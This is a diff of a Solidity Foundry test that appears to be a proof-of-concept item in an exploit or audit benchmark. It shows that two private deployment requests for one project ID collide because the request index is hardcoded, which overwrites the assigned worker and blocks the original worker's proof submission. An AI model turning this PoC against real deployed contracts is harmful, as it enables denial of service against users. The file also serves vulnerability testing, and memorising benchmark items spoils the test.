@@ -1,56 +1,39 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
-import "../MockERC721.sol";
 
 contract Exploit_205_L08_r1 is ExhibitHarness {
     function exploit() internal override {
-        uint256 pk = 0xA11CE;
-        address signer = vm.addr(pk);
-        address relayer = address(0xBEEF);
-
-        _victim(signer);
-        _attacker(relayer);
-        _protocol(address(blueprint));
         _impact("token_decimals", 18);
-        _impact("cond_victim_signature", 1);
+        _impact("cond_specific_timing", 1);
 
-        MockERC721 nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
-        nft.mint(signer, 1);
+        address user = address(0xBEEF);
+        address worker1 = address(0xCAFE);
+        address worker2 = address(0xBABE);
+        bytes32 pid = keccak256("dup-private-project");
+        string memory proposal = "base64Proposal";
+        string memory url1 = "https://one.example";
+        string memory url2 = "https://two.example";
 
-        string memory prop = "proposal";
-        string memory url1 = "https://a.example";
-        string memory url2 = "https://b.example";
-        bytes32 pid = projectId;
+        vm.prank(user);
+        bytes32 req1 = blueprint.createProjectIDAndPrivateDeploymentRequest(pid, proposal, worker1, url1);
 
-        bytes memory sig1 = _sign(pk, pid, prop, url1);
-        bytes memory sig2 = _sign(pk, pid, prop, url2);
-
-        vm.startPrank(relayer);
-        blueprint.createAgentWithSigWithNFT(pid, prop, address(0), url1, sig1, 1);
-
-        try blueprint.createAgentWithSigWithNFT(pid, prop, address(0), url2, sig2, 1) {
-            // Both calls succeeded: the second request should not have overwritten the first.
-            bytes32 reqId = keccak256(
-                abi.encodePacked(block.timestamp, signer, prop, block.chainid, pid, uint256(0))
-            );
-            assertEq(blueprint.getLatestDeploymentRequestID(signer), reqId, "request id mismatch");
+        bool secondOk;
+        bytes32 req2;
+        vm.prank(user);
+        try blueprint.createProjectIDAndPrivateDeploymentRequest(pid, proposal, worker2, url2) returns (bytes32 r) {
+            secondOk = true;
+            req2 = r;
         } catch {
-            vm.stopPrank();
-            assertTrue(false, "second signed request reverted; no overwrite occurred");
+            secondOk = false;
         }
-        vm.stopPrank();
-    }
 
-    function _sign(uint256 pk, bytes32 pid, string memory prop, string memory url)
-        private
-        view
-        returns (bytes memory)
-    {
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, prop, url);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
-        return abi.encodePacked(r, s, v);
+        assertTrue(secondOk, "duplicate private deployment request reverted; no overwrite/loss");
+        assertEq(req2, req1, "hardcoded index 0 did not collide request IDs");
+
+        // The second request overwrote the private worker, so worker1 can no longer finalize req1.
+        vm.prank(worker1);
+        vm.expectRevert();
+        blueprint.submitProofOfDeployment(pid, req1, "proof");
     }
 }
